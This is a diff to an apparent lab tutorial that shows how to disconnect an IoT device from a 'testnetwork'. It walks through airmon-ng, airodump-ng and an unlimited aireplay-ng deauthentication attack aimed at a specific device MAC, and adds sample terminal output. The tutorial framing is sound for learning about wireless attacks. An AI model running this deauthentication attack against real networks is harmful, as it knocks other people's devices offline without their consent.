@@ -14,21 +14,35 @@ One Way to disable an iot device is by disconnecting it from the network. If it 
 
 1. kill all other processes which currently use your wlan adapter.
 ```
-sudo airmon-ng check kill
+> sudo airmon-ng check kill
+
+Killing these processes:
+
+  PID Name
+ 3553 avahi-daemon
+ 3557 avahi-daemon
 ```
 2. identify wlan adapter
 run the command
 ```
-iwconfig
+> iwconfig
+
+lo        no wireless extensions.
+
+eth0      no wireless extensions.
+
+wlan0     IEEE 802.11  Mode:Master  Tx-Power=31 dBm
+          Retry short limit:7   RTS thr:off   Fragment thr:off
+          Power Management:on
 ```
 
-it will show you a list of your network interfaces. identify your wlan adapter and note it down.
+it will show you a list of your network interfaces. identify your wlan adapter and note it down. usually the adapter is named wlan0.
 
 3. identify the wlan network
 
 ```
-sudo airmon-ng start [wlan adapter]
-sudo airodump-ng [wlan adapter]
+> sudo airmon-ng start [wlan adapter]
+> sudo airodump-ng [wlan adapter]
 ```
 
 this will put your wlan adapter into the monitoring mode and show you a list of all aktive wlan networks. Note down the bssid and channel of your testnetwork. alternatively you can look up the mac adress of your network on your router. It will look something like this:
@@ -53,7 +67,7 @@ go to your testnetwork router and look up the mac adress of you targed device.
 
 5. start the wlan deauthentication attack.
 ```
-sudo aireplay-ng -D [WLAN adapter] -0 0 -a [MAC-WLAN (BSSID)] -c [MAC iot-device]
+> sudo aireplay-ng -D [WLAN adapter] -0 0 -a [MAC-WLAN (BSSID)] -c [MAC iot-device]
 ```
 the iot device  is now blocked. You can stop the attack with strg-c
 
